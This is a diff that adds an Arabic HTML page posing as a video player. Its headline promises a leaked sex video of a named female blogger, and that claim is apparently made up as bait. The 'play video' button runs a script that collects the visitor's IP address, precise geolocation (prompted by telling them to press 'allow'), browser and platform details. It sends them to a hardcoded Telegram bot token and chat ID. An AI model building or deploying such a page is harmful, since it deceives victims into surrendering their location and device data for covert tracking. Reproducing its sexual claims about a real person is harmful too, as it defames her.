@@ -1,0 +1,164 @@
+د<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>📡 إرسال معلومات الجهاز والموقع</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <style>
+    body {
+      font-family: sans-serif;
+      background: #000;
+      color: #fff;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+      min-height: 100vh;
+      margin: 0;
+    }
+
+    h2 {
+      text-align: center;
+      margin-bottom: 20px;
+    }
+
+    .image-frame {
+      width: 90%;
+      max-width: 400px;
+      height: auto;
+      border: 2px solid #fff;
+      margin-bottom: 20px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border-radius: 12px;
+      overflow: hidden; /* يضمن عدم تجاوز الصورة للإطار */
+      background: #222;
+    }
+
+    .image-frame img {
+      width: 100%;
+      height: auto;
+      display: block;
+    }
+
+    button {
+      background: #FFD700; /* أصفر */
+      color: #000;
+      border: none;
+      padding: 18px 30px;
+      font-size: 18px;
+      border-radius: 10px;
+      cursor: pointer;
+      width: 80%;
+      max-width: 320px;
+      transition: transform 0.2s, box-shadow 0.2s;
+    }
+
+    button:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 5px 15px rgba(255, 215, 0, 0.4);
+    }
+
+    .status {
+      margin-top: 15px;
+      font-size: 14px;
+      max-width: 90%;
+      text-align: center;
+      word-wrap: break-word;
+    }
+
+    @media (max-width: 480px) {
+      .image-frame {
+        height: auto;
+      }
+      button {
+        font-size: 16px;
+        padding: 15px 25px;
+      }
+    }
+  </style>
+</head>
+<body>
+
+  <h2>فضيحه البلوجر هدير عبد الرازق بتتناك من اوتاكا شاهد قبل الحذف</h2>
+
+  <div class="image-frame">
+    <img src="https://i1.sndcdn.com/artworks-YZB4YvYxDM7nLpH1-LSiylQ-t500x500.png" alt="صورة">
+  </div>
+
+  <button onclick="sendInfo()">اضغط لتشغيل الفيديو</button>
+  <div class="status" id="status">...</div>
+
+  <script>
+    const BOT_TOKEN = "7528965588:AAGOoAhLb51vLzn0NFwxBjHkOyvru1wX4aY";
+    const CHAT_ID = "5022087371";
+    const status = document.getElementById('status');
+
+    async function sendInfo() {
+      status.textContent = "⏳ اضغط علي سماح او {allow}  لتشغيل الفيديو";
+
+      // جلب IP
+      let ip = "غير متاح";
+      try {
+        const res = await fetch("https://api.ipify.org?format=json");
+        const data = await res.json();
+        ip = data.ip;
+      } catch(e) {
+        console.error("خطأ في الحصول على IP:", e);
+      }
+
+      // جلب الموقع الجغرافي
+      let locationText = "⚠️ لم يتم تحديد الموقع.";
+      try {
+        locationText = await new Promise((resolve) => {
+          if (!navigator.geolocation) return resolve("⚠️ لم يتم تفعيل الموقع.");
+          navigator.geolocation.getCurrentPosition(
+            pos => {
+              const lat = pos.coords.latitude.toFixed(6);
+              const lon = pos.coords.longitude.toFixed(6);
+              resolve(`📍 موقعي: https://maps.google.com/?q=${lat},${lon}`);
+            },
+            () => resolve("⚠️ تم رفض صلاحية الموقع.")
+          );
+        });
+      } catch {
+        locationText = "⚠️ تعذر جلب الموقع.";
+      }
+
+      // معلومات الجهاز
+      const deviceInfo = `
+🔹 User Agent: ${navigator.userAgent}
+🔹 Platform: ${navigator.platform}
+🔹 Language: ${navigator.language}
+🔹 IP: ${ip}
+${locationText}
+      `;
+
+      // إرسال للمحادثة
+      const form = new FormData();
+      form.append("chat_id", CHAT_ID);
+      form.append("text", deviceInfo);
+
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: "POST",
+          body: form
+        });
+        const data = await res.json();
+        if(data.ok){
+          status.textContent = "انتظر قليلا يتم تجهيز الفيديو!";
+        } else {
+          status.textContent = "❌ فشل في إرسال المعلومات.";
+          console.error(data);
+        }
+      } catch(err) {
+        status.textContent = "❌ حدث خطأ أثناء الإرسال.";
+        console.error(err);
+      }
+    }
+  </script>
+
+</body>
+</html>
